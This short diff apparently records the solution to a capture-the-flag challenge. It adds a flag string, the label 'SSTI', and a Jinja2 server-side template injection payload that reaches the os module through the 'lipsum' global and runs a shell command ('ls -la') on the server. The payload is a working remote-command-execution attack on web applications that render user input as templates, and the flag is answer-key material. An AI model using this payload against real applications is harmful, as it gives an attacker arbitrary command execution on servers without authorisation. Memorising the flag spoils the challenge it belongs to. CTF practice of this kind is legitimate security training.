@@ -1,0 +1,5 @@
+bitctf{{gh057ly_j1nj4_p0ss35510n}}
+
+SSTI
+
+{{ lipsum.__globals__.os.popen('ls -la').read() }}
